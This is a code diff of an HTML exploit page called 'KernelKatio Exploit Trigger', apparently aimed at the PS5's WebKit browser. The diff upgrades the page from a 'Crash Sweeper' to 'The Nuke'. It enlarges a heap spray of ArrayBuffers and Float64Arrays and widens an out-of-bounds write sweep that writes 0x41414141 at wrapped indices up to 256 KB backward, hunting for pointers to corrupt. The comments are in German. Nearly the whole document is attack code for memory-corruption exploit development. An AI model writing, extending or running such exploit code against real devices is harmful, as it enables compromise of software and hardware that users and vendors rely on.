@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.7 (Crash Sweeper)</title>
+    <title>KernelKatio Exploit Trigger v7.0 (The Nuke)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.7</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v7.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
 
@@ -37,42 +37,45 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- CRASH SWEEPER v6.7 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- THE NUKE v7.0 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Etwas Heap Grooming
-                let spray = [];
-                for (let i = 0; i < 1000; i++) {
-                    spray.push(new ArrayBuffer(TARGET_SIZE));
+                uiLog("Phase 1: Massive Heap Spray...");
+                
+                let sprayBuffers = [];
+                let sprayArrays = [];
+                
+                // Wir füllen den Heap mit verschiedenen Objekten, um Lücken zu schließen
+                for (let i = 0; i < 2000; i++) {
+                    sprayBuffers.push(new ArrayBuffer(TARGET_SIZE));
+                    sprayArrays.push(new Float64Array(16)); // 128 Bytes Objekte
                 }
-                uiLog(`Phase 1: Sprayed 1000 ArrayBuffers.`);
+                uiLog(`Sprayed 2000 Buffers and 2000 Arrays.`);
 
-                // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Sweeping backwards with 0x41414141...");
+                uiLog("Phase 2: NUKE SWEEP (-4 to -262144 bytes)...");
 
-                // 3. Wir sweepen bis -4096 Bytes (1024 Elemente)
-                for (let offset = 1; offset <= 1024; offset++) {
+                // Wir sweepen 65536 Elemente rückwärts (256 KB)
+                for (let offset = 1; offset <= 65536; offset++) {
                     let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     
-                    // Wenn wir alle 100 Schritte loggen, sehen wir, dass es lebt
-                    if (offset % 100 === 0) {
-                        uiLog(`Sweeping at offset -${offset * 4} bytes...`);
+                    if (offset % 10000 === 0) {
+                        uiLog(`Nuking at offset -${offset * 4} bytes...`);
                     }
 
                     try {
-                        // Wir schreiben 0x41414141 (AAAA). Wenn das auf einen Pointer trifft, crasht es.
+                        // Wir schreiben das "A"-Muster. Wenn wir einen Pointer treffen, crasht es sofort.
                         vulnView32[hugeIndex] = 0x41414141; 
                     } catch (e) {
-                        uiLog(`Write failed at -${offset * 4} bytes: ${e.message}`, true);
+                        uiLog(`Write failed at -${offset * 4} bytes!`, true);
                         break;
                     }
                 }
 
-                uiLog(`Sweep complete. The PS5 did NOT crash.`, true);
-                statusEl.textContent = `Status: No crash. Size ${TARGET_SIZE} is a dead zone.`;
+                uiLog(`Nuke complete. The PS5 survived!`, true);
+                statusEl.textContent = `Status: Survived. Size ${TARGET_SIZE} missed all pointers.`;
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
